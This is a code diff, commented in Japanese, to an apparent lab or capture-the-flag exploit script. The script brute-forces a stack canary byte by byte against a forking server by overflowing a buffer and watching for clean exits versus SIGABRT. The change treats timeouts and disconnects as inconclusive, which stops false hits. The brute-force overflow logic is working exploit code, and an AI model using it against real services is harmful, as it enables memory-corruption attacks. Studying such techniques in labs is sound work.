@@ -33,14 +33,23 @@ class Server:
         self.io = spawn(BIN, no_aslr=False)
         self.forks = 0
 
-    def ask(self, payload: bytes) -> bytes:
-        """1 レコード送って、親が出す判定行を返す。"""
+    def ask(self, payload: bytes):
+        """1 レコード送って、親が出す判定行を返す。時間切れ・切断は None。
+
+        以前は時間切れを b"" で返し、呼び出し側が「その推測は外れ」と同じ扱いに
+        していた。1回の遅延で当たり値を飛ばすだけでなく、遅れて届いた
+        `child exit 0` を次の推測への応答として読むと**偽の当たり**を確定し得る。
+        時間切れは判定不能として扱い、総当たりを止める。
+        """
         self.io.send(len(payload).to_bytes(2, "little") + payload)
         self.forks += 1
         while True:
-            line = self.io.recvline(timeout=5)
+            try:
+                line = self.io.recvline(timeout=15)
+            except EOFError:
+                return None
             if not line:
-                return b""
+                return None
             if line.startswith((b"child signal", b"child exit")):
                 return line.strip()
 
@@ -58,7 +67,12 @@ def main():
         for guess in range(256):
             if srv.forks > MAX_FORKS:
                 break
-            if srv.ask(b"A" * BUF + known + bytes([guess])) == b"child exit 0":
+            ans = srv.ask(b"A" * BUF + known + bytes([guess]))
+            if ans is None:
+                print("fork サーバが応答しない（時間切れ／切断）。判定を続けない")
+                srv.close()
+                return 1
+            if ans == b"child exit 0":
                 hit = guess
                 tries.append(guess + 1)
                 break
@@ -70,8 +84,14 @@ def main():
 
     print(f"canary={known.hex()} 試行={tries} 合計={sum(tries)} fork={srv.forks}")
 
-    good = srv.ask(b"A" * BUF + known) == b"child exit 0"
-    bad = srv.ask(b"A" * BUF + b"\x00" + b"\xff" * 7) == b"child signal 6"
+    good_ans = srv.ask(b"A" * BUF + known)
+    bad_ans = srv.ask(b"A" * BUF + b"\x00" + b"\xff" * 7)
+    if good_ans is None or bad_ans is None:
+        print("対照実験で fork サーバが応答しない")
+        srv.close()
+        return 1
+    good = good_ans == b"child exit 0"
+    bad = bad_ans == b"child signal 6"
     print(f"回収した値で通す={good} / わざと間違えると SIGABRT={bad} fork={srv.forks}")
     srv.close()
 
